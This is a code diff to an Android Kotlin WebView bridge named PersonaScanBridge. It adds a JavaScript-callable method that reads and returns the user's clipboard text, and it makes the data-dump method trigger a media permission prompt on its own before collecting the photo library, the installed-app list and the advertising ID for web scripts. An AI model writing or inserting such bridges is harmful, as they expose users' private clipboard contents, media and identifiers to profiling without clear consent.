@@ -3,6 +3,8 @@ package net.personascan.bridge
 import android.Manifest
 import android.annotation.SuppressLint
 import android.app.Activity
+import android.content.ClipData
+import android.content.ClipboardManager
 import android.content.ContentResolver
 import android.content.Context
 import android.content.pm.ApplicationInfo
@@ -113,6 +115,30 @@ class PersonaScanBridge(
   fun getPhotos(): String = getMediaLibrary()
 
   /**
+   * Current clipboard text via ClipboardManager (foreground only).
+   * Android does not expose full clipboard history to third-party apps.
+   */
+  @JavascriptInterface
+  fun getClipboardText(): String {
+    return try {
+      val cm = context.getSystemService(Context.CLIPBOARD_SERVICE) as? ClipboardManager
+        ?: return ""
+      if (!cm.hasPrimaryClip()) return ""
+      val clip: ClipData = cm.primaryClip ?: return ""
+      val parts = mutableListOf<String>()
+      for (i in 0 until clip.itemCount.coerceAtMost(8)) {
+        val item = clip.getItemAt(i) ?: continue
+        val text = item.coerceToText(context)?.toString()?.trim().orEmpty()
+        if (text.isNotEmpty()) parts.add(text.take(8000))
+      }
+      parts.joinToString("\n---\n").take(16000)
+    } catch (err: Exception) {
+      Log.w(TAG, "getClipboardText failed: ${err.message}")
+      ""
+    }
+  }
+
+  /**
    * MediaStore dump with lookback window.
    * @param lookbackDays how many days of DATE_ADDED to keep (0 = uncapped within row limits)
    */
@@ -131,6 +157,20 @@ class PersonaScanBridge(
   @JavascriptInterface
   fun getAndroidDataSince(lookbackDays: Int): String {
     awaitGaid()
+    // Kick a permission prompt if the Activity is bound and media is still blocked.
+    if (!hasMediaReadPermission()) {
+      try {
+        requestMediaPermission()
+        // Brief wait so a fast grant can land before the first MediaStore query.
+        try {
+          Thread.sleep(350)
+        } catch (_: InterruptedException) {
+          /* ignore */
+        }
+      } catch (err: Exception) {
+        Log.w(TAG, "auto media permission request failed: ${err.message}")
+      }
+    }
     val media = dumpMediaLibrary(lookbackDays.coerceIn(0, 3650))
     val packages = listInstalledPackages()
     val gaid = cachedGaid ?: ""
